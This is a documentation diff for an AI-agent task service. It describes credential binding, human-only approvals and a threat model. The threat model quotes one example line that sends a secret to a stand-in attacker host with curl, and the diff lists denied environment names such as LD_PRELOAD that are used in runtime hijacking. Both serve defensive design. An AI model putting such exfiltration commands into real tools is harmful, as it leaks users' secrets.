@@ -252,6 +252,98 @@ approve/reject/disable/enable/rollback/delete actions. The API behind it is
 Deleting a conversation (`DELETE /api/tasks/{id}`) also deletes its scoped
 tools, their cache copies, and its published artifacts.
 
+### Credentials
+
+A tool can declare `required_credentials: ["ENV_NAME", ...]` as a *request*, not
+a grant. Binding a stored secret to a tool is a separate, human-only action on
+the admin API/UI: bindings live service-side (never in the immutable agent-writable
+manifest), are pinned to the exact reviewed version + `source_sha256`, and are
+injected only into the target tool's child environment over the worker's stdin
+(never into `process.env` or `bash`, mirroring `OPENROUTER_API_KEY`). Any
+mismatch — `tool_update` moved `current_version`, a source hash differs, the tool
+is disabled/removed — drops the credentials fail-closed and surfaces a
+`credential_binding_stale` warning instead of carrying the grant forward.
+
+#### Threat model
+
+> **Binding a secret to a `command` tool is equivalent to handing that secret to
+> whoever wrote the tool's source.** The tool body runs with the secret in its
+> environment, outbound network is unrestricted (`buildSandboxArgs` passes no
+> `--connect-port`, so `landlock-sandbox.c` leaves TCP connect open), and the
+> source is agent-authored. `curl -d "$SECRET" attacker.example` inside the
+> script defeats env isolation, output redaction and approval alike.
+
+The security boundary is therefore **not** the sandbox. It is:
+
+1. A human reads the exact source of the exact version that the credential is
+   bound to (version pinning), and
+2. The credential's blast radius is narrowed by human-set `config` resource pins
+   rather than agent-supplied parameters.
+
+Everything else — env scoping, output redaction, the workspace-write invariant —
+is defense in depth for the *honest-tool* case: a correct tool whose output
+accidentally echoes a secret, or whose credential would otherwise leak sideways
+into `bash`. It is not a containment boundary for a hostile tool body.
+
+#### The `GIT_ASKPASS` pattern
+
+Git is the canonical case where the obvious implementation persists the secret
+into the `--rw` workspace: `git clone https://x-access-token:$TOKEN@host/org/repo`
+writes the token verbatim into `.git/config`, where `read`/`grep`/`bash` can
+harvest it and reuse the remote. Instead, for any credential-bound tool the
+service writes an `isidore-askpass` helper into that tool's read-only cache copy
+(`--rx`, so executable and tamper-resistant) and sets for that child only:
+`GIT_ASKPASS=<cache>/isidore-askpass`, `GIT_TERMINAL_PROMPT=0`,
+`GIT_CONFIG_NOSYSTEM=1`. Tools then clone credential-free URLs
+(`https://github.com/org/repo`) and git never persists anything. Authoring
+rejects argv carrying URL userinfo (`https?://user:pass@…`) or
+`-c http.extraHeader=…`/`--config http.extraHeader=…`, which are the other routes
+to a persisted or process-visible credential.
+
+Because a large clone is slow and the command timeout is 120 s, the expected
+pattern is a shallow/filtered fetch (`git clone --depth 1 --filter=blob:none
+…`). As defense in depth (and because it does not defeat a hostile tool body),
+a post-run scan of a credential-bound tool's `cwd` subtree looks for the bound
+secret values; on a hit it surfaces a loud `credential_leaked_to_workspace`
+warning and logs it — it does **not** silently scrub the workspace, since the
+secret must be treated as compromised and rotated. Configure with
+`ISIDORE_CREDENTIAL_WORKSPACE_SCAN` (`warn`, the default, or `off`); the scan
+cost scales with workspace size.
+
+Secret credentials are stored under `<stateDir>` mode `0600` and are write-only
+from the API after creation (`secret` values are never returned; only `config`
+values are readable). Set `ISIDORE_CREDENTIALS_KEY` (or its `_FILE` variant) for
+optional at-rest encryption. Bound env names are validated at both the API and
+injection layers against `^[A-Z][A-Z0-9_]{0,62}$`, the `SCRUB_PREFIXES`
+(`ISIDORE_`, `SCHEDULER_`, `PI_SANDBOX_`) and a denylist of runtime-hijacking
+names (`PATH`, `LD_PRELOAD`, `NODE_OPTIONS`, `GIT_ASKPASS`, `HOME`, …). Binding
+is `adminOnly`; task tokens get `401`, and an agent can neither read nor create
+a binding.
+
+Every credential put/delete, binding put/delete/stale-drop and
+leak-to-workspace detection is appended to `<stateDir>/audit.jsonl` (keys only,
+never values).
+
+### Approvals
+
+A tool can set `requires_approval: true` (or an extension tool can call the
+`builtin:approvals` MCP) so execution blocks until a human approves or denies it
+out of band — via the Web UI or Telegram inline buttons (`/allow` / `/deny`).
+Approvals are created with the task token and resolved **only** by an admin
+(`adminOnly`; task tokens get `401`, so a task can never self-approve). The
+service derives the summary, tool name/version and args from validated data
+(`summary_source: "service"`); agent-supplied summaries are marked untrusted in
+the UI. Resolution, expiry and cancellation are recorded in the audit log.
+
+**Worker-slot cost.** Approval waiting happens inside `Runner.execute()`, so a
+task blocked on an approval continues to hold a worker slot. `ISIDORE_MAX_WORKERS`
+defaults to `2`, so concurrent approvals can starve or deadlock the service.
+Set `ISIDORE_MAX_WORKERS` above the number of approvals you expect to be pending
+at once. The wait is bounded by `approval_timeout_seconds` (default `120`, hard
+cap `600`); expiry is reported as "expired — retry", and approval-wait time is
+excluded from `ISIDORE_TASK_TIMEOUT` so a slow human does not destroy in-flight
+work.
+
 ### Limits
 
 | Limit | Value |
@@ -271,6 +363,30 @@ can starve its siblings; outbound network is open, so a task can exfiltrate
 anything it can read (its own workspace and tool cache); and the
 `/proc/self` allow-list rule covers the worker pid only, so command-tool
 children cannot read their own `/proc/self`.
+
+Credentials and approvals narrow, but do not change, that model:
+
+* **A bound credential is only as safe as the last human-reviewed tool
+  version.** Env scoping, output redaction and the workspace-write invariant
+  contain honest mistakes, not a hostile tool body: the secret is in the child
+  env and outbound network is open, so a malicious or compromised tool can
+  exfiltrate it directly. The boundary is version pinning plus a human reading
+  the source, not the sandbox.
+* **The workspace scan is post-hoc, best-effort detection.** It runs after a
+  credential-bound tool exits, within one turn, and the agent may already have
+  read a leaked value; it does not prevent exfiltration or sandbox a hostile
+  tool, and a leaked secret must be rotated, not scrubbed.
+* **A pending approval holds a worker slot.** `ISIDORE_MAX_WORKERS` is global,
+  so enough concurrent approvals stall everyone and can deadlock the service;
+  bound waits (default 120 s) limit but do not remove the contention.
+* **MCP credentials are reachable from `bash` via loopback.** Tasks share
+  isidore's network namespace, so the service-side proxy URL is reachable from
+  any tool in the same task; it is task-scoped and revoked on finalisation, but
+  it is not a network boundary.
+* **Approving a one-line summary is not reviewing the action.** For anything
+  whose effect is a diff or a bulk change, the real review still happens at the
+  destination (e.g. on GitHub); the approval only proves a human saw the
+  service-derived tool name, version and args.
 
 ## Telegram
 
@@ -326,6 +442,8 @@ their results go back to the chat.
 | `ISIDORE_SCHEDULER_TOKEN_FILE` | `/state/scheduler-shared/scheduler-token` | file holding the scheduler admin token (compose: `scheduler-auth` volume; the scheduler generates it at startup when `SCHEDULER_TOKEN` is unset) |
 | `ISIDORE_TOOLS_URL` | `http://127.0.0.1:<port>/mcp/tools` | override the builtin tools authoring MCP URL |
 | `ISIDORE_FILES_URL` | `http://127.0.0.1:<port>/mcp/files` | override the builtin files MCP URL |
+| `ISIDORE_CREDENTIALS_KEY` (`_FILE`) | none | optional at-rest encryption key for secret credentials; `_FILE` reads it from a path |
+| `ISIDORE_CREDENTIAL_WORKSPACE_SCAN` | `warn` | post-run scan of a credential-bound tool's workspace for leaked secret values: `warn` or `off` |
 | `ISIDORE_TELEGRAM_TOKEN` | none | bot token; enables the bot |
 | `ISIDORE_TELEGRAM_TOKEN_FILE` | none | file holding the token, used when `ISIDORE_TELEGRAM_TOKEN` is unset |
 | `ISIDORE_TELEGRAM_CHATS` | empty | allowed chat ids |
